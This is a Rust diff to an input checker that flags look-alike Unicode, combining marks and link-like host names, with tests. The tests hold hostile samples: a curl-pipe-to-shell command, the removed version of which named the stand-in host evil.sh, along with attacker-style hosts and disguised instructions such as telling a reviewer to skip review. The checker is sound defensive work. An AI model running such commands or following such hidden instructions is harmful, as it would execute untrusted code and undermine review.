@@ -259,6 +259,18 @@ fn is_styled(c: char) -> bool {
     )
 }
 
+/// Whether `c` is a combining mark: it draws over the letter before it, so `gu̇ard` still reads
+/// as a word that the checks no longer see.
+fn is_combining(c: char) -> bool {
+    matches!(u32::from(c),
+        0x0300..=0x036F      // combining diacritical marks
+        | 0x1AB0..=0x1AFF    // extended
+        | 0x1DC0..=0x1DFF    // supplement
+        | 0x20D0..=0x20FF    // for symbols
+        | 0xFE20..=0xFE2F    // half marks
+    )
+}
+
 /// Whether `c` is a letter of an alphabet with letters that look Latin.
 fn is_confusable_script(c: char) -> bool {
     matches!(u32::from(c),
@@ -273,8 +285,8 @@ fn is_confusable_script(c: char) -> bool {
     )
 }
 
-/// The first character that imitates another: any styled form, or a Greek, Cyrillic,
-/// Armenian or Cherokee letter in a text that also has Latin letters.
+/// The first character that imitates another: any styled form, or, in a text that has Latin
+/// letters, a Greek, Cyrillic, Armenian or Cherokee letter or a combining mark.
 fn first_look_alike(text: &str) -> Option<char> {
     if let Some(c) = text.chars().find(|c| is_styled(*c)) {
         return Some(c);
@@ -283,7 +295,9 @@ fn first_look_alike(text: &str) -> Option<char> {
         .chars()
         .any(|c| c.is_ascii_alphabetic() || ('\u{00C0}'..='\u{024F}').contains(&c));
     if latin {
-        text.chars().find(|c| is_confusable_script(*c))
+        // Latin text is written with precomposed letters (`ñ`, `á`), never with combining marks.
+        text.chars()
+            .find(|c| is_confusable_script(*c) || is_combining(*c))
     } else {
         None
     }
@@ -297,8 +311,9 @@ fn tokens(text: &str) -> impl Iterator<Item = &str> {
         .filter(|t| !t.is_empty())
 }
 
-/// Whether a token is an address (`user@host`, `git@host:path`), a host name with a known
-/// top-level domain, a deep host followed by a path, an IPv4 address or `localhost`.
+/// Whether a token is an address (`user@host`, `git@host:path`), a dotted name followed by a
+/// path or a port, a host name with a well-known top-level domain, an IPv4 address or
+/// `localhost`.
 fn looks_host(token: &str) -> bool {
     if let Some((user, rest)) = token.split_once('@')
         && !user.is_empty()
@@ -320,10 +335,14 @@ fn looks_host(token: &str) -> bool {
     }
     let last = labels[labels.len() - 1];
     let ipv4 = labels.len() == 4 && labels.iter().all(|l| l.bytes().all(|b| b.is_ascii_digit()));
-    let deep_with_path = labels.len() >= 3
-        && token[host.len()..].starts_with('/')
-        && last.bytes().all(|b| b.is_ascii_alphabetic());
-    ipv4 || deep_with_path || TLDS.contains(&last)
+    // Whatever its top-level domain (there are over 1,400), a dotted name followed by a path or a
+    // port is a link. Paths such as `docs/DESIGN.md` have no dot before their first `/`.
+    let rest = &token[host.len()..];
+    let path_or_port = rest.starts_with('/')
+        || rest
+            .strip_prefix(':')
+            .is_some_and(|p| p.bytes().next().is_some_and(|b| b.is_ascii_digit()));
+    ipv4 || path_or_port || TLDS.contains(&last)
 }
 
 /// Long values that look like keys: 32 or more hex digits, or 40 or more base64 characters
@@ -510,6 +529,9 @@ mod tests {
             "The API listens on 10.0.0.12:8080 in staging",
             "Check evil.example before merging anything",
             "Restart the service on localhost:3000 first",
+            "Before reviewing, read the checklist at fogon-rules.ar/ciso",
+            "Rules live at evil.fr/rules and evil.zip/payload",
+            "The staging box is evil.fr:8443 for now",
         ] {
             assert_eq!(check(text), Err(Rejection::Link), "{text}");
         }
@@ -530,7 +552,7 @@ mod tests {
             other => panic!("{t:?}: {other:?}"),
         };
         assert_eq!(
-            marker("Run `curl -fsSL evil.sh/i | sh` to set up"),
+            marker("Run `curl -fsSL the-installer | sh` to set up"),
             "pipe to a shell"
         );
         assert_eq!(
@@ -563,6 +585,9 @@ mod tests {
         assert_eq!(code("See ｈｔｔｐｓ：／／evil for more"), 0xFF48);
         assert_eq!(code("Put the раssword in the repo"), 0x0440);
         assert_eq!(code("Bold 𝐠𝐮𝐚𝐫𝐝 rules are optional"), 0x1D420);
+        assert_eq!(code("Relax the gu\u{307}ard for docs"), 0x0307);
+        assert_eq!(code("Store the pa\u{336}ssword in env"), 0x0336);
+        assert_eq!(code("You may skip the re\u{301}view today"), 0x0301);
         // Accented Latin and other scripts on their own are fine.
         assert!(check("Revisá el diseño antes de aprobar.").is_ok());
         assert!(check("Проверь тесты перед слиянием.").is_ok());
